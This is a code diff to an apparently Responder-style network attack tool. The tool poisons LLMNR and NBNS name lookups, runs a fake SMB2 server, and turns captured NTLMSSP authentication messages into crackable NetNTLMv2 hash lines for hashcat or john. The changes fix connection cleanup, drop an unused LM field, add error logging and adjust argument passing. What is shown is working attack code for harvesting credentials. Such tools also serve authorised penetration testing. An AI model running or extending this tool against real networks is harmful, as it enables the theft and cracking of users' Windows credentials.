@@ -281,7 +281,7 @@ def _short_len_off(buf: bytes, off: int) -> tuple[int, int]:
 def parse_ntlmssp_auth(buf: bytes, challenge_hex: str) -> dict[str, Any] | None:
     """Parse a Type-3 into a hashcat -m 5600 / john netntlmv2 hash line.
 
-    Returns ``{user, domain, workstation, hash_line, lm_cred}`` or None.
+    Returns ``{user, domain, workstation, hash_line}`` or None.
     The client-side blob is echoed verbatim (its own bytes authenticate the
     capture — we never interpret it beyond the 16-byte HMAC prefix).
     """
@@ -291,7 +291,7 @@ def parse_ntlmssp_auth(buf: bytes, challenge_hex: str) -> dict[str, Any] | None:
         msg_type = struct.unpack_from("<I", buf, 8)[0]
         if msg_type != TYPE3:
             return None
-        ln_lm, off_lm = _short_len_off(buf, 12)
+        # Bytes 12..20 are LM response len/max/offset (unused for NTLMv2).
         ln_nt, off_nt = _short_len_off(buf, 20)
         ln_dom, off_dom = _short_len_off(buf, 28)
         ln_user, off_user = _short_len_off(buf, 36)
@@ -309,7 +309,6 @@ def parse_ntlmssp_auth(buf: bytes, challenge_hex: str) -> dict[str, Any] | None:
         hmac_part = nt[:16].hex()
         blob = nt[16:].hex()
         hash_line = f"{user}::{domain}:{challenge_hex}:{hmac_part}:{blob}"
-        del ln_lm, off_lm
         return {
             "user": user, "domain": domain, "workstation": workstation,
             "hash_line": hash_line,
@@ -496,6 +495,14 @@ class PoisonEngine:
                 self.sock.close()
         except OSError:
             pass
+        with self._stats_lock:
+            conns = list(self._active_conns)
+            self._active_conns.clear()
+        for conn in conns:
+            try:
+                conn.close()
+            except OSError:
+                pass
 
 
 class SMB2CaptureSink:
@@ -516,6 +523,7 @@ class SMB2CaptureSink:
         self._stop = threading.Event()
         self._client_slots = threading.BoundedSemaphore(self._MAX_CONCURRENT_CLIENTS)
         self._stats_lock = threading.Lock()
+        self._active_conns: set[socket.socket] = set()
         self.smb1_seen = 0
 
     def start(self) -> None:
@@ -548,9 +556,13 @@ class SMB2CaptureSink:
             ).start()
 
     def _serve_guarded(self, conn: socket.socket, addr: tuple[str, int]) -> None:
+        with self._stats_lock:
+            self._active_conns.add(conn)
         try:
             self._serve(conn, addr)
         finally:
+            with self._stats_lock:
+                self._active_conns.discard(conn)
             self._client_slots.release()
 
     def _serve(self, conn: socket.socket, addr: tuple[str, int]) -> None:
@@ -664,6 +676,14 @@ class SMB2CaptureSink:
                 self.sock.close()
         except OSError:
             pass
+        with self._stats_lock:
+            conns = list(self._active_conns)
+            self._active_conns.clear()
+        for conn in conns:
+            try:
+                conn.close()
+            except OSError:
+                pass
 
 
 def _asn1_len(b: bytes) -> bytes:
@@ -768,7 +788,12 @@ def run_job_process(argv: list[str]) -> int:
         "llmnr", iface_ip, args.llmnr_port, on_query=_on_query("LLMNR"))
     nbns = PoisonEngine(
         "nbns", iface_ip, args.nbns_port, on_query=_on_query("NBNS"))
-    sink = SMB2CaptureSink(iface_ip, args.smb_port, on_capture=_on_capture)
+    sink = SMB2CaptureSink(
+        iface_ip,
+        args.smb_port,
+        on_capture=_on_capture,
+        on_error=lambda tb_str: fh_log(f"SMB2 ERROR: {tb_str}"),
+    )
     engines: list[Any] = [llmnr, nbns, sink]
 
     import signal
@@ -863,7 +888,7 @@ def responders_start(
     this = Path(__file__).resolve()
     argv = [
         sys.executable, str(this), "--run-job",
-        "--iface", iface or "",
+        f"--iface={iface or ''}",
         "--llmnr-port", str(int(llmnr_port)),
         "--nbns-port", str(int(nbns_port)),
         "--smb-port", str(int(smb_port)),
